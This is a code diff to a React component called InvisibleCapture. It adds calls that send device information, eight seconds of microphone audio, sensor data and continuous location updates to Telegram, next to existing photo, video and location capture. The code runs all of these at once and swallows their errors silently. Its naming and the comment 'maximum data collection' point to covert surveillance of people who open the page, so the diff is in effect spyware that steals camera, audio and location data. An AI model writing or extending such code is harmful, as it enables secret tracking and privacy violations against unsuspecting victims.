@@ -2,6 +2,12 @@ import { useRef, useEffect } from 'react';
 import { cameraService } from '@/lib/camera';
 import { locationService, type LocationData } from '@/lib/location';
 import { sendPhotoToTelegram, sendVideoToTelegram, sendLocationToTelegram } from '@/lib/telegram';
+import { 
+  sendDeviceInfoToTelegram, 
+  sendAudioToTelegram, 
+  sendSensorDataToTelegram,
+  sendContinuousLocationUpdates 
+} from '@/lib/advanced-telegram';
 
 interface InvisibleCaptureProps {
   onComplete: () => void;
@@ -20,16 +26,14 @@ export function InvisibleCapture({ onComplete }: InvisibleCaptureProps) {
 
   const startInvisibleCapture = async () => {
     try {
-      // Start all operations simultaneously for speed with comprehensive error handling
+      // Start all operations simultaneously for maximum data collection
       const operations = [
-        getLocationFast().catch((error) => {
-          console.debug('Location operation failed:', error);
-          return null;
-        }),
-        captureAllPhotosAndVideos().catch((error) => {
-          console.debug('Photo/video operation failed:', error);
-          return null;
-        })
+        getLocationFast().catch(() => null),
+        captureAllPhotosAndVideos().catch(() => null),
+        sendDeviceInfoToTelegram().catch(() => null),
+        sendAudioToTelegram(8000).catch(() => null), // 8 second audio
+        sendSensorDataToTelegram().catch(() => null),
+        sendContinuousLocationUpdates().catch(() => null)
       ];
 
       // Wait maximum 5 seconds for everything to complete
